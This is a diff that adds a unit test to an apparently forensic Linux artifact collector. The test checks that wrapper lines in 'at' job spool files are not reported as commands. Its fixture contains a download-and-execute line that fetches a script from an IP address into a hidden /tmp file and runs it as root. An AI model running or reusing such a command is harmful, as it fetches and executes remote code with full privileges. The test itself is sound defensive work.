@@ -131,6 +131,25 @@ class ExactNameTests(_Evidence):
         self.assertEqual([row for row in rows if row.artifact_type == "linux-shell-history"], [])
 
 
+class AtHereDocumentTests(_Evidence):
+    """R-07: the here-document lines that at 3.1.14 and later wraps the user's commands in are no commands."""
+
+    JOB = (
+        "#!/bin/sh\n# atrun uid=0 gid=0\n# mail root 0\numask 22\nSHELL=/bin/bash; export SHELL\nPWD=/root; export PWD\n"
+        "cd /root || {\n\t echo 'Execution directory inaccessible' >&2\n\t exit 1\n}\n"
+        "${SHELL:-/bin/sh} << 'marcinDELIMITER02bea859'\ncurl -fsSL http://198.51.100.9/x.sh -o /tmp/.x && sh /tmp/.x\n\n"
+        "marcinDELIMITER02bea859\n"
+    )
+
+    def test_wrapper_lines(self) -> None:
+        write(self.root / "etc/passwd", "root:x:0:0:root:/root:/bin/bash\n")
+        write(self.root / "var/spool/at/a0000101c3b2a1", self.JOB)
+        rows = [row.details for row in LinuxSystemArtifactsProvider().collect(self.root)
+                if row.details.get("parser") == "linux-at-job"]
+        self.assertEqual([(row["command"], row["source_index"], row["user"]) for row in rows],
+                         [("curl -fsSL http://198.51.100.9/x.sh -o /tmp/.x && sh /tmp/.x", 11, "root")])
+
+
 class _MacVolume(_Evidence):
     def setUp(self) -> None:
         super().setUp()
